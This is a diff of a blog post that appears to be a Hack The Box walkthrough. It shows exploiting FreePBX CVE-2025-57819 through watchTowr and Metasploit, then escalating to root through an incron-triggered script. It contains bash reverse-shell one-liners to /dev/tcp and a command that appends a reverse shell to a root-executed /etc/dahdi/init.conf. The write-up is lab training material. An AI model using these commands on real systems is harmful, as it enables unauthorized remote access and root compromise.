@@ -1,6 +1,6 @@
 ---
 title: Connected - Hack The Box Walkthrough
-date: 2026-11-10 00:00:00 +/-0530
+date: 2026-12-12 00:00:00 +/-0530
 categories: [HTB Machine Writeups, Easy]
 tags: [cve-2025-57819,sqli,cronjobs,linux] 
 media_subpath: /assets/img/connected/
@@ -68,18 +68,21 @@ echo "<machine-ip> connected.htb" | sudo tee -a /etc/hosts
 ### Web Enumeration
 As we visit connected.htb we are given a freepbx admin panel. Now if we pay a closer look on the freepbx version displayed at the bottom we'll note that it is 16.0.40.7.
 
-![](freepbx-ver.png){: .shadow w="800"}
+![](freepbx-ver.png){: .shadow w="900"}
 
 ## Vulnerability Assessment
 Now we see the freepbx version is below 16.0.89 which is vulnerable to unauthenticated SQLi leading to RCE (CVE-2025-57819). Now there are two ways I figured out to exploit this, one is through watchTowr and the other through Metasploit. I'll show both the process here but for the priv escalation process i'll be using the metasploit shell as it is easy to follow for most, but the process for both will be the same as we are spawning the same bash shell.
 
 ## Initial Foothold
 ### watchTowr
-While I was searching for exploits I came across a post by a Sonny and Piotr explaining the full exploit, how it works and in the end the automation tool - watchTowr. You can read the full documentation [here](https://labs.watchtowr.com/you-already-have-our-personal-data-take-our-phone-calls-too-freepbx-cve-2025-57819/) if you are interested and download watchTowr from [here](https://github.com/watchtowrlabs/watchTowr-vs-FreePBX-CVE-2025-57819?ref=labs.watchtowr.com)
+While I was searching for exploits I came across a post by a Sonny and Piotr explaining the full exploit, how it works and in the end the automation tool - watchTowr.
 
+![](freepbx.png){: .shadow w="900"}
+
+You can read the full documentation [here](https://labs.watchtowr.com/you-already-have-our-personal-data-take-our-phone-calls-too-freepbx-cve-2025-57819/) if you are interested and download watchTowr from [here](https://github.com/watchtowrlabs/watchTowr-vs-FreePBX-CVE-2025-57819?ref=labs.watchtowr.com). 
 Then we use it to get RCE
 
-![](watchtower.png){: .shadow w="800"}
+![](watchtower.png){: .shadow w="900"}
 
 Setup a listener using `nc -nlvp 4444` and send this bash command after url encoding it
 ```terminal
@@ -87,27 +90,27 @@ bash -i >& /dev/tcp/<local-ip>/4444 0>&1
 ```
 And we'll have our first foothold
 
-![](user-shell.png){: .shadow w="800"}
+![](user-shell.png){: .shadow w="900"}
 
 ### Metasploit
 The process is simple: you search for freepbx -> choose a module (3 in our case)
 
-![](msf.png){: .shadow w="800"}
+![](msf.png){: .shadow w="900"}
 
 Fill the required options -> hit run and we get a meterpreter session
 
-![](msf2.png){: .shadow w="800"}
+![](msf2.png){: .shadow w="900"}
 
 And then we can simply get the user flag
 
-![](user-flag.png){: .shadow w="800"}
+![](user-flag.png){: .shadow w="900"}
 
 ## Privilege Escalation
 Okayy now it's time to get root. Spawn a shell and look for the cron jobs (you can also get a reverse shell after spawning the shell if you want or prefer that interface)
 ```terminal
 cat /etc/incron.d/*
 ```
-![](shell.png){: .shadow w="800"}
+![](shell.png){: .shadow w="900"}
 
 Now let's see what are the writable files in the /etc directory
 
@@ -116,21 +119,21 @@ find /etc -writable 2>/dev/null | grep -v "/etc/wanpipe\|/etc/asterisk\|/etc/sch
 ```
 > _The directories (`/etc/wanpipe`, `/etc/asterisk`, and `/etc/schmooze`) are excluded as "false positives" because FreePBX intentionally grants the `asterisk` user write permissions to them so the web interface can generate and update configuration files means `asterisk` owns or has write access to hundreds of files in those three folders by design, leaving them in the `find` output floods our terminal and hides actual misconfigurations. We are looking for a **writable file outside those standard GUI folders** that gets executed or sourced by `root` during that restart sequence_
 
-![](etc-w.png){: .shadow w="800"}
+![](etc-w.png){: .shadow w="900"}
 
 Okay dadhi has quite some writable files, and as it appears in both the outputs let's give it a try. The `/var/spool/asterisk/sysadmin/dahdi_restart IN_CLOSE_WRITE /usr/sbin/sysadmin_dahdi_restart` line seems interesting. What it says is if `/var/spool/asterisk/sysadmin/dahdi_restart` was written to then `/usr/sbin/sysadmin_dahdi_restart` will trigger. So we'll now take a loot at `/usr/sbin/sysadmin_dahdi_restart` and see what it holds
 
 ```terminal
 cat /usr/sbin/sysadmin_dahdi_restart
 ```
-![](dadhi1.png){: .shadow w="800"}
+![](dadhi1.png){: .shadow w="900"}
 
 Okay so it triggers `/etc/init.d/dadhi`. Let's check that then
 
 ```terminal
 cat /etc/init.d/dadhi
 ```
-![](dadhi2.png){: .shadow w="800"}
+![](dadhi2.png){: .shadow w="900"}
 
 Okay, so it uses the `/etc/dadhi/init.conf`. **BINGO!** we got our file. Now all we have to do is setup a listener `nc -nlvp 6666`, write out reverse shell to `/etc/dadhi/init.conf` and write something to `/var/spool/asterisk/sysadmin/dahdi_restart`. This will trigger the cronjob and hence trigger our payload that will give us a root shell on our listener.
 
@@ -138,11 +141,11 @@ Okay, so it uses the `/etc/dadhi/init.conf`. **BINGO!** we got our file. Now all
 echo 'bash -c "bash -i >& /dev/tcp/<local-ip>/6666 0>&1" &' >> /etc/dahdi/init.conf
 echo "restart" > /var/spool/asterisk/sysadmin/dahdi_restart
 ```
-![](root-shell.png){: .shadow w="800"}
+![](root-shell.png){: .shadow w="900"}
 
 And now we can just cat out out flag
 
-![](root-flag.png){: .shadow w="800"}
+![](root-flag.png){: .shadow w="900"}
 
 **And we successfully pwned the machine.**
 
